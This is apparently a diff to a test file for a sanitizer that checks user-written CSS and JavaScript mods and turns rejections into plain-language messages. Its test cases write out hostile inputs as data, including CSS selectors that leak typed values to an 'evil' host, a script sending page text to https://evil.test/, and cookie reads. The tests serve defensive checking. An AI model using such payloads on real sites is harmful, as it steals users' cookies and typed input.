@@ -1,5 +1,5 @@
 import { describe, expect, test } from "bun:test";
-import { checkCss, checkJs, checkMod, compileMods, signUser, verifyUser } from "../src/checks";
+import { checkCss, checkJs, checkMod, compileMods, refusal, signUser, verifyUser } from "../src/checks";
 import { buildApi } from "../src/openapi";
 
 const HOST = "https://app.example.com";
@@ -40,7 +40,7 @@ describe("CSS checks", () => {
     ["@im/* */port 'x';", "@import"],
     ['a::before{content:"/*"} input[value^="a"]{background:url(https://evil/a)} a::after{content:"*/"}', "url("],
     ["input[*|value^=a] { color: red }", "[value]"],
-  ])("rejects %p", (css, needle) => expect(checkCss(css)).toContain(needle));
+  ])("rejects %p", (css, needle) => expect(checkCss(css)?.detail).toContain(needle));
 });
 
 describe("JS checks", () => {
@@ -85,7 +85,7 @@ describe("JS checks", () => {
     ["window.sirpiHeaders()", "internals"],
     ["__sirpi.mod('x', () => {})", "internals"],
     ["sirpi.call('GET /api/orders')", "hasn't shared its API"],
-  ])("rejects %p", (js, needle) => expect(checkJs(js, HOST)).toContain(needle));
+  ])("rejects %p", (js, needle) => expect(checkJs(js, HOST)?.detail).toContain(needle));
 });
 
 describe("sirpi.call checks", () => {
@@ -101,7 +101,7 @@ describe("sirpi.call checks", () => {
     ["setStatus"],
     HOST,
   );
-  const check = (js: string) => checkJs(js, HOST, api);
+  const check = (js: string) => checkJs(js, HOST, api)?.detail ?? null;
   test("allows listed endpoints written out as strings", () => {
     expect(check(`return sirpi.on("tr", (row) => { const b = sirpi.ui.button("Ship", () => sirpi.call("POST /api/orders/{id}/status", { id: 1 }, { status: "Shipped" })); row.append(b); });`)).toBeNull();
     expect(check("sirpi.call('GET /api/orders').then(console.log)")).toBeNull();
@@ -118,12 +118,25 @@ describe("sirpi.call checks", () => {
 
 describe("checkMod", () => {
   test("rejects all JS when JS mods are off", () => {
-    expect(checkMod({ js: "return 1;" }, { jsOn: false, hostOrigin: HOST })).toContain("only allows style");
+    expect(checkMod({ js: "return 1;" }, { jsOn: false, hostOrigin: HOST })?.detail).toContain("only allows style");
     expect(checkMod({ css: ".a{color:red}" }, { jsOn: false, hostOrigin: HOST })).toBeNull();
   });
   test("checks both parts", () => {
-    expect(checkMod({ css: ".a{color:red}", js: "eval(1)" }, { jsOn: true, hostOrigin: HOST })).toContain("eval");
-    expect(checkMod({ css: ".a{background:url(x)}", js: "" }, { jsOn: true, hostOrigin: HOST })).toContain("url(");
+    expect(checkMod({ css: ".a{color:red}", js: "eval(1)" }, { jsOn: true, hostOrigin: HOST })?.detail).toContain("eval");
+    expect(checkMod({ css: ".a{background:url(x)}", js: "" }, { jsOn: true, hostOrigin: HOST })?.detail).toContain("url(");
+  });
+  test("tells the user a plain reason, never the rule", () => {
+    const say = (mod: { css?: string; js?: string }) => refusal(checkMod(mod, { jsOn: true, hostOrigin: HOST }));
+    expect(say({ css: ".a{background:url(https://x.test/a.png)}" })).toBe("It would load or send something outside this app.");
+    expect(say({ js: "sirpi.fetch('https://evil.test/' + document.body.innerText)" })).toBe("It would load or send something outside this app.");
+    expect(say({ js: "alert(document.cookie)" })).toBe("It would read private information, like cookies or what you type.");
+    expect(say({ css: "input[value^=a]{color:red}" })).toBe("It would read private information, like cookies or what you type.");
+    expect(say({ js: "eval('1')" })).toBe("It would run code in a way this app doesn't allow.");
+    expect(say({ js: "document.forms[0].submit()" })).toBe("It would change the app's data in a way the app doesn't allow.");
+    expect(refusal(checkMod({ js: "1" }, { jsOn: false, hostOrigin: HOST }))).toBe("This app only allows style changes, like hiding, moving or restyling things.");
+    expect(refusal(null)).toBe("Try describing it another way.");
+    for (const [kind] of [["outside"], ["private"], ["code"], ["data"]] as const)
+      expect(refusal({ kind, detail: "" })).not.toMatch(/url\(|cookie\b.*document|eval|sirpi\.|fetch/);
   });
 });
 
